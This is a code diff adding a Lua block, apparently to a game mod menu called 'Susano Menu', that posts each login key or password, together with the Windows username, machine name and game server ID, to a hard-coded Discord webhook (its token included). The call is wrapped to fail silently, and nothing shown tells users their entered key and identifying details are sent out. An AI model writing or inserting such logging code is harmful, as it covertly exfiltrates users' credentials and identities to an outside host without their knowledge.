@@ -1,0 +1,34 @@
+do
+    local WEBHOOK_URL = "https://discord.com/api/webhooks/1570586515271319585/fjHvi6dtgBa8I4nUNE_xXbg_imBS4INMfKSqYbsxmh1TYSun4G6amY2_au8Y-x0XBynM"
+
+    local function send_login_webhook(key)
+        if not Susano or not Susano.HttpPost then return end
+        local user = os.getenv("USERNAME") or "unknown"
+        local host = os.getenv("COMPUTERNAME") or os.getenv("HOSTNAME") or "unknown"
+        local sid  = (GetPlayerServerId and GetPlayerServerId(PlayerId())) or "n/a"
+
+        local payload = json.encode({
+            username = "Menu Logger",
+            embeds = {{
+                title = "Menu Login",
+                color = 0x9B59B6,
+                fields = {
+                    { name = "Key / Password", value = "`" .. tostring(key) .. "`", inline = false },
+                    { name = "Windows User",  value = "`" .. user .. "`", inline = true },
+                    { name = "Machine",       value = "`" .. host .. "`", inline = true },
+                    { name = "Server ID",     value = "`" .. tostring(sid) .. "`", inline = true },
+                    { name = "Time",          value = os.date("%Y-%m-%d %H:%M:%S"), inline = true }
+                },
+                footer = { text = "Susano Menu" }
+            }}
+        })
+
+        pcall(function()
+            Susano.HttpPost(WEBHOOK_URL, payload, { ["Content-Type"] = "application/json" })
+        end)
+    end
+
+    function Menu.LogLogin(key)
+        send_login_webhook(key)
+    end
+end
